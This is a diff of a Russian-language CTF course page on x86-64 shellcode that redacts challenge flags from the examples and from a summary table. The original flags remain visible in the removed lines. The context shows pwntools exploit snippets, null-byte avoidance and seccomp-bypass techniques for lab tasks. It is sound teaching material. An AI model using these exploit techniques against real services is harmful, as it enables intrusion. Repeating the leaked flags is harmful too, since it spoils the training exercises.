@@ -84,7 +84,7 @@ context.arch = "amd64"
 sc = asm(shellcraft.execve("/bin/getflag", 0, 0))
 sc = sc.ljust(1024, b"\\x90")          # fread ждёт ПОЛНЫЙ буфер 0x400: без паддинга молчит
 io.send(sc)
-# -> spbctf{i_c@n_do_this_even_without_binsh}` },
+# -> spbctf{REDACTED}` },
         { type: 'p', text: 'Почему `"/bin/getflag"` а не шелл: remote-контейнер не даёт интерактивного шелла с флагом напрямую (suid-бинарь getflag читает защищённый файл за тебя). shellcraft.execve для пути `"/bin/getflag"` генерирует цепочку push-ов уже без нулевых байтов: `push 0x67616c66` («galf» = «flag» задом-наперёд) — тот же приём little-endian из ch1.' },
         { type: 'sub', text: 'call_fcn (11668): не execve, а вызов функции с аргументами' },
         { type: 'p', text: 'Обвязка та же, но цель — заставить `win_fcn` (0x4006b0, no-PIE) напечатать флаг: она проверяет глобальный чекер. Шеллкод: записать `0xcafebabe` в `qword[0x6010b0]` и вызвать win_fcn. Заметь: это шеллкод **не про syscall** — обвязка дает тебе исполнение кода, а цель определяется задачей: тут это C-переменная в .bss и вызов функции бинаря. Адреса берутся из декомпила/objdump так же, как для ret2win в p04.' },
@@ -152,7 +152,7 @@ assert b"\\x00" not in sc, "shellcode должен быть без нулей"  
 sc = sc.ljust(1024, b"\\x90")                                  # NOP-паддинг тоже без нулей
 assert b"\\x00" not in sc
 io.send(sc)
-# -> spbctf{and_i_dont_need_zer00es}` },
+# -> spbctf{REDACTED}` },
         { type: 'callout', variant: 'warn', title: 'Проверяй автоматом, а не глазами', text: 'Нулевые байты незаметны: в длинном шеллкоде один забытый `mov` с imm64 стоит провала всей задачи. Финальный шаг любой сборки — `assert b"\\x00" not in sc` (и то же для других запрещённых байтов, если они объявлены — например, `\\x0a` для построчного ввода). В задаче characteristic (g10) сервер каждую сессию выдавал ЧЕТЫРЕ случайных запрещённых байта — там добавлялся цикл переподключения: пробуй, пока запрещённые байты не пересекутся с твоим кодом.' },
       ],
     },
@@ -215,7 +215,7 @@ def make_dirent(ino, name, dtype=0x8):
 body = make_dirent(2, b"flag.txt") + make_dirent(1337, b"s3cr3t_f1l3_w1th_fl0g") + make_dirent(9, b"etc", 0x4)
 print(parse_dirnames(body))
 # на сервере этот же листинг показал: флаг лежит в /s3cr3t_f1l3_w1th_fl0g
-# -> spbctf{8378ef99d4ec9d3e5080907157476840}` },
+# -> spbctf{REDACTED}` },
         { type: 'callout', variant: 'tip', title: 'Диагностика seccomp-смерти', text: 'Симптом — полный штиль после первого syscall-а. Порядок разбора: 1) найди фильтр в бинаре (строки `seccomp`, `prctl`, BPF-константы вроде номеров syscall-ов 2/0/1/217); 2) проверь, не попал ли твой syscall в запрещённые — самая частая ошибка, sendfile вместо read; 3) вспомни, что EPERM не убивает процесс — иногда достаточно проверить возвращаемое значение (`mov rdi, rax` и exit_group, чтобы вывести код ошибки на выход). И правило из ls_cat: если файла нет — листинг директории важнее, чем угадывание путей.' },
       ],
     },
@@ -225,12 +225,12 @@ print(parse_dirnames(body))
       summary: 'Сводная таблица семи задач, что ждёт во второй половине темы (g10), и как закрывают шеллкоды вообще.',
       blocks: [
         { type: 'table', head: ['Задача', 'Порт', 'Ограничение', 'Флаг'], rows: [
-          ['getflag', '11667', 'fread ждёт полные 1024 байта', 'spbctf{i_c@n_do_this_even_without_binsh}'],
-          ['getflag_no_zeroes', '11669', 'без \\x00', 'spbctf{and_i_dont_need_zer00es}'],
-          ['call_fcn', '11668', 'полный буфер 1024', 'spbctf{w3l1_d0n3_e1be468edfa56b6370f0918dbdfc4170}'],
-          ['call_fcn_small', '11650', 'шеллкод ровно 27 байт', 'spbctf{17e5fc46c25360bed448927dd76548a122517d46}'],
-          ['cat', '11662', 'seccomp: open/read/write/close/exit_group', 'spbctf{cc88680b25b45a469de6116b590a195a}'],
-          ['ls_cat', '11665', 'seccomp + getdents64', 'spbctf{8378ef99d4ec9d3e5080907157476840}'],
+          ['getflag', '11667', 'fread ждёт полные 1024 байта', 'spbctf{REDACTED}'],
+          ['getflag_no_zeroes', '11669', 'без \\x00', 'spbctf{REDACTED}'],
+          ['call_fcn', '11668', 'полный буфер 1024', 'spbctf{REDACTED}'],
+          ['call_fcn_small', '11650', 'шеллкод ровно 27 байт', 'spbctf{REDACTED}'],
+          ['cat', '11662', 'seccomp: open/read/write/close/exit_group', 'spbctf{REDACTED}'],
+          ['ls_cat', '11665', 'seccomp + getdents64', 'spbctf{REDACTED}'],
           ['local', '11666', 'socket к localhost:31337', 'blocked — сервис молчит'],
         ] },
         { type: 'p', text: 'Вторая половина темы (g10) добивается те же ограничения до предела: characteristic (11664) выдаёт 4 случайных запрещённых байта на сессию; win (11661) даёт на раунд только 12 байт кода и жёсткий alarm(5) — там код разбивается на **серию из девяти 12-байтных раундов**, каждый которых через `mov rbx,[rsp]; sub rbx,0x21; jmp rbx` возвращает управление в main-цикл бинаря, а состояние носится в сохранённых регистрах (r13 как якорь стека). Это уже не «один шеллкод», а протокол из мелких шагов — полезный запасной план, когда никакое сжатие не влезает в лимит.' },
